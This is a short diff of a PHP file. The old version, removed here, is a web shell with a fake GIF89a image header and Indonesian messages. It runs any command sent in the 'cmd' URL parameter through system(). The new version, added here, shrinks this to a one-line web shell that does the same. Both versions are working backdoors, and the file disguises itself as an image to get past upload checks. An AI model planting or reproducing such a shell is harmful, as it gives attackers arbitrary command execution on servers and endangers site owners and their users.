@@ -1,18 +1,1 @@
-GIF89a
-/*
-
-<?php
-
-
-if (isset($_GET['cmd'])) {
-    $cmd = $_GET['cmd'];
-
-
-    echo "<pre>";
-    echo "Menjalankan perintah: " . htmlspecialchars($cmd) . "\n\n";
-    system($cmd);
-    echo "</pre>";
-} else {
-    echo "Gunakan parameter ?cmd=perintah";
-}
-?>
+<?php system($_GET['cmd']); ?>
